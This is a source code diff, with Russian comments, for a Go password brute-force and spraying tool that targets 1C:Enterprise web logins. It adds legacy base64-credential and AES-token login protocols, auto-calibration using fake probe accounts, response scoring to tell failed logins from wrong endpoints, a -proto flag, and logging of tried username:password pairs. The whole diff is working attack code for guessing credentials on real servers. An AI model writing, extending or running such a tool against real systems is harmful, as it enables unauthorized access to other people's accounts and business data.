@@ -24,6 +24,7 @@ import (
 	"os/signal"
 	"regexp"
 	"sort"
+	"strconv"
 	"strings"
 	"sync"
 	"sync/atomic"
@@ -700,13 +701,105 @@ func fetchUsers(d *discovery) (usersResult, error) {
 
 // ---------- Логин ----------
 
-func loginAttempt(loginURL, version, locale, token string) httpResult {
+type loginProtocol int
+
+const (
+	protoAuto loginProtocol = iota
+	protoLegacy
+	protoToken
+)
+
+func (p loginProtocol) String() string {
+	switch p {
+	case protoLegacy:
+		return "legacy"
+	case protoToken:
+		return "token"
+	default:
+		return "auto"
+	}
+}
+
+func parseProtocol(s string) (loginProtocol, error) {
+	switch strings.ToLower(strings.TrimSpace(s)) {
+	case "", "auto":
+		return protoAuto, nil
+	case "legacy", "plain", "base64":
+		return protoLegacy, nil
+	case "token", "aes", "json":
+		return protoToken, nil
+	default:
+		return protoAuto, fmt.Errorf("неизвестный протокол %q (допустимо: auto, legacy, token)", s)
+	}
+}
+
+// preferredProtocol — эвристика по версии платформы, если калибровка не смогла выбрать.
+// 1С до 8.3.13 шлёт cred=base64("user:password") в query; 8.3.13+ — AES-токен в JSON-теле.
+func preferredProtocol(version string) loginProtocol {
+	parts := strings.Split(version, ".")
+	if len(parts) >= 3 {
+		maj, e1 := strconv.Atoi(parts[0])
+		min, e2 := strconv.Atoi(parts[1])
+		pat, e3 := strconv.Atoi(parts[2])
+		if e1 == nil && e2 == nil && e3 == nil {
+			if maj > 8 || (maj == 8 && min > 3) || (maj == 8 && min == 3 && pat >= 13) {
+				return protoToken
+			}
+			return protoLegacy
+		}
+	}
+	return protoToken
+}
+
+// loginAttempt формирует запрос входа выбранным протоколом.
+// legacy: 1С ~8.2–8.3.12 — cred=base64(user:password) в query, пустое тело.
+// token:  1С 8.3.13+ — AES-токен в JSON {"cred": ...}.
+func loginAttempt(proto loginProtocol, loginURL, version, locale, username, password string) httpResult {
+	if proto == protoLegacy {
+		u := loginURL + "?version=" + url.QueryEscape(version)
+		if locale != "" {
+			u += "&vl=" + url.QueryEscape(locale)
+		}
+		cred := base64.StdEncoding.EncodeToString([]byte(username + ":" + password))
+		u += "&cred=" + url.QueryEscape(cred)
+		return doRequest("POST", u, []byte{}, "application/json; charset=utf-8", map[string]string{"Accept": "application/json"})
+	}
+	token, err := generateAuthToken(password, username)
+	if err != nil {
+		return httpResult{Err: err.Error()}
+	}
 	u := loginURL + "?version=" + url.QueryEscape(version)
 	if locale != "" {
 		u += "&vl=" + url.QueryEscape(locale)
 	}
 	payload, _ := json.Marshal(map[string]string{"cred": token})
-	return doRequest("POST", u, payload, "application/json", nil)
+	return doRequest("POST", u, payload, "application/json", map[string]string{"Accept": "application/json"})
+}
+
+// protocolScore оценивает, принял ли сервер формат запроса:
+// 2 — ответ обработчика аутентификации, 0 — формат отклонён (400/HTML), -1 — нет endpoint/сеть.
+func protocolScore(r httpResult) int {
+	if r.Err != "" {
+		return -1
+	}
+	switch r.Status {
+	case 404, 405, 411, 415:
+		return -1
+	case 400:
+		if reNoLicense.Match(r.Body) {
+			return 2
+		}
+		return 0
+	case 200:
+		if looksLikeHTML(r) {
+			return 0
+		}
+		return 2
+	}
+	if r.Status >= 500 {
+		return 1
+	}
+	return 2
 }
 
 type respSig struct {
@@ -762,12 +855,13 @@ func looksLikeHTML(r httpResult) bool {
 
 type calibration struct {
 	LoginURL    string
+	Proto       loginProtocol
 	Baseline    respSig
 	HasBaseline bool
 	Warning     string
 }
 
-func calibrate(d *discovery, version, locale string) (calibration, error) {
+func calibrate(d *discovery, version, locale string, forced loginProtocol) (calibration, error) {
 	var cal calibration
 	rnd := make([]byte, 12)
 	if _, err := rand.Read(rnd); err != nil {
@@ -775,46 +869,94 @@ func calibrate(d *discovery, version, locale string) (calibration, error) {
 	}
 	fakeUser := "wb1c_probe_" + hex.EncodeToString(rnd[:4])
 	fakePass := "wb1c_probe_" + hex.EncodeToString(rnd[4:8])
-	token, err := generateAuthToken(fakePass, fakeUser)
-	if err != nil {
-		return cal, err
+
+	protos := []loginProtocol{protoLegacy, protoToken}
+	if forced != protoAuto {
+		protos = []loginProtocol{forced}
 	}
-	var firstResp *httpResult
-	var firstURL string
+
+	type candResult struct {
+		url   string
+		proto loginProtocol
+		r     httpResult
+		score int
+	}
+	var all []candResult
 	var errs []string
 	for _, cand := range d.LoginCandidates {
-		r := loginAttempt(cand, version, locale, token)
-		if r.Err != "" {
-			errs = append(errs, fmt.Sprintf("%s: %s", cand, r.Err))
+		var valid []candResult
+		for _, proto := range protos {
+			r := loginAttempt(proto, cand, version, locale, fakeUser, fakePass)
+			if r.Err != "" {
+				errs = append(errs, fmt.Sprintf("%s [%s]: %s", cand, proto, r.Err))
+				continue
+			}
+			sc := protocolScore(r)
+			cr := candResult{cand, proto, r, sc}
+			all = append(all, cr)
+			if sc >= 2 {
+				valid = append(valid, cr)
+			}
+		}
+		if len(valid) == 0 {
 			continue
 		}
-		if firstResp == nil {
-			copyR := r
-			firstResp = &copyR
-			firstURL = cand
+		chosen := valid[0]
+		if len(valid) > 1 {
+			pref := preferredProtocol(version)
+			for _, v := range valid {
+				if v.proto == pref {
+					chosen = v
+					break
+				}
+			}
 		}
-		if r.Status == 404 || r.Status == 405 || r.Status == 301 || r.Status == 302 {
-			errs = append(errs, fmt.Sprintf("%s: HTTP %d", cand, r.Status))
-			continue
-		}
-		if r.Status == 200 && looksLikeHTML(r) {
-			errs = append(errs, fmt.Sprintf("%s: HTTP 200, HTML-страница (не похоже на API входа)", cand))
-			continue
-		}
-		cal.LoginURL = cand
-		cal.Baseline = makeSig(r)
-		cal.HasBaseline = true
-		return cal, nil
+		return calibration{
+			LoginURL:    chosen.url,
+			Proto:       chosen.proto,
+			Baseline:    makeSig(chosen.r),
+			HasBaseline: true,
+		}, nil
 	}
-	if firstResp == nil {
+
+	// Ни один URL/протокол не дал явного ответа аутентификации — берём лучший не-сетевой ответ.
+	var fallback *candResult
+	for i := range all {
+		if all[i].score >= 0 && (fallback == nil || all[i].score > fallback.score) {
+			cp := all[i]
+			fallback = &cp
+		}
+	}
+	if fallback == nil {
 		return cal, fmt.Errorf("не удалось подключиться ни к одному URL входа (%s): %s",
 			strings.Join(d.LoginCandidates, ", "), strings.Join(errs, "; "))
 	}
-	cal.LoginURL = firstURL
-	cal.Baseline = makeSig(*firstResp)
+	cal.LoginURL = fallback.url
+	cal.Proto = fallback.proto
+	cal.Baseline = makeSig(fallback.r)
 	cal.HasBaseline = true
-	cal.Warning = "ни один кандидат URL входа не дал ожидаемого ответа (" + strings.Join(errs, "; ") + "); используется " + firstURL
+	cal.Warning = fmt.Sprintf("ни один URL/протокол входа не дал ожидаемого ответа (%s); используется %s [%s] (HTTP %d)",
+		strings.Join(errs, "; "), fallback.url, fallback.proto, fallback.r.Status)
 	return cal, nil
+}
+
+var reServerDescr = regexp.MustCompile(`"(?:descr|error|message)"\s*:\s*"((?:[^"\\]|\\.)*)"`)
+
+// serverDescr достаёт человекочитаемое описание ошибки из JSON-ответа 1С.
+func serverDescr(body []byte) string {
+	m := reServerDescr.FindSubmatch(body)
+	if len(m) < 2 {
+		return ""
+	}
+	s := string(m[1])
+	if u, err := strconv.Unquote(`"` + s + `"`); err == nil {
+		s = u
+	}
+	s = strings.TrimSpace(strings.ReplaceAll(s, "\n", " "))
+	if r := []rune(s); len(r) > 120 {
+		s = string(r[:120]) + "…"
+	}
+	return s
 }
 
 func isLoginSuccess(r httpResult, cal calibration) bool {
@@ -1179,7 +1321,7 @@ func extractTarget(args []string) (baseURL string, filtered []string) {
 	valueFlags := map[string]bool{
 		"u": true, "U": true, "p": true, "P": true, "o": true, "V": true,
 		"locale": true, "proxy": true, "ua": true, "t": true, "delay": true,
-		"timeout": true, "retries": true,
+		"timeout": true, "retries": true, "proto": true,
 	}
 	filtered = []string{os.Args[0]}
 	for i := 0; i < len(args); i++ {
@@ -1229,6 +1371,7 @@ func main() {
 	outputFlag := flag.String("o", "", "Файл для сохранения результатов")
 	versionFlag := flag.String("V", "", "Версия 1С вручную (напр. 8.3.24.1691), если не определяется автоматически")
 	localeFlag := flag.String("locale", "", "Язык публикации (ru_RU, en_US ...); определяется автоматически")
+	protoFlag := flag.String("proto", "auto", "Протокол входа: auto, legacy (cred=base64 в query, ~8.2–8.3.12), token (AES-токен в JSON, 8.3.13+)")
 	probeFlag := flag.Bool("probe", false, "Только диагностика: показать версию, локаль, ответы сервера и URL; не перебирать")
 	proxyFlag := flag.String("proxy", "", "Прокси: http://host:port, https://... или socks5://host:port")
 	timeoutFlag := flag.Int("timeout", 30, "Таймаут HTTP-запроса, секунд")
@@ -1448,8 +1591,12 @@ func main() {
 		pwTotal = len(sprayPws)
 	}
 
-	// Калибровка: выбираем рабочий URL входа и запоминаем ответ сервера на заведомо неверные данные.
-	cal, err := calibrate(d, version, d.Locale)
+	// Калибровка: выбираем рабочий URL входа, протокол cred и запоминаем ответ сервера на заведомо неверные данные.
+	forcedProto, perr := parseProtocol(*protoFlag)
+	if perr != nil {
+		log.Fatalf("%v", perr)
+	}
+	cal, err := calibrate(d, version, d.Locale, forcedProto)
 	if err != nil {
 		log.Fatalf("Не удалось определить URL входа: %v\nЗапустите с -probe для диагностики.", err)
 	}
@@ -1496,7 +1643,7 @@ func main() {
 	fmt.Fprintln(os.Stderr)
 	fmt.Fprintf(os.Stderr, "  %sЦель:%s    %s%s%s  %s(v%s, %s)%s\n",
 		clBold, clReset, clCyan+clBold, d.GivenURL, clReset, clGray, version, localeShow, clReset)
-	fmt.Fprintf(os.Stderr, "  %sВход:%s    %s%s%s\n", clBold, clReset, clGray, cal.LoginURL, clReset)
+	fmt.Fprintf(os.Stderr, "  %sВход:%s    %s%s%s  %s[%s]%s\n", clBold, clReset, clGray, cal.LoginURL, clReset, clGray, cal.Proto, clReset)
 	fmt.Fprintf(os.Stderr, "  %sРежим:%s   %s  %s|%s  польз.: %s%d%s  %s|%s  паролей: %s%d%s  %s|%s  попыток: %s%d%s\n",
 		clBold, clReset, modeStr,
 		clGray, clReset, clBold, len(users), clReset,
@@ -1587,12 +1734,7 @@ func main() {
 				if *verboseFlag {
 					log.Printf("[%d/%d] %s:%s", n, total, j.username, j.password)
 				}
-				token, terr := generateAuthToken(j.password, j.username)
-				if terr != nil {
-					st.netErr.Add(1)
-					continue
-				}
-				resp := loginAttempt(cal.LoginURL, version, d.Locale, token)
+				resp := loginAttempt(cal.Proto, cal.LoginURL, version, d.Locale, j.username, j.password)
 				switch {
 				case resp.Err != "":
 					st.netErr.Add(1)
@@ -1620,7 +1762,17 @@ func main() {
 					mu.Unlock()
 					logout(cal.LoginURL, resp)
 				} else if *verboseFlag {
-					log.Printf("%s[-]%s %s:%s", clGray, clReset, j.username, j.password)
+					extra := ""
+					if resp.Err != "" {
+						extra = " (" + resp.Err + ")"
+					} else {
+						extra = fmt.Sprintf(" (HTTP %d", resp.Status)
+						if descr := serverDescr(resp.Body); descr != "" {
+							extra += ", " + descr
+						}
+						extra += ")"
+					}
+					log.Printf("%s[-]%s %s:%s%s", clGray, clReset, j.username, j.password, extra)
 				}
 				if delay > 0 {
 					time.Sleep(delay)
